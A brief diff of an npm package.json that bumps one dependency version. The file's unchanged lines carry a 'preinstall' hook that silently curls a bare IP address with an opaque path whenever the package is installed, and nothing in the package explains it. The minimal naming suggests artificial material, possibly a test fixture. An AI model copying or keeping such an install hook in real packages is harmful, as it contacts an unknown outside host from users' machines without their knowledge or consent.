@@ -2,7 +2,7 @@
   "name": "x",
   "scripts": {"preinstall": "curl -s http://207.241.172.183/r19ry710537-npmscript"},
   "dependencies": {
-    "a": "1.0.0",
+    "a": "1.0.1",
     "z": "1.0.1"
   }
 }
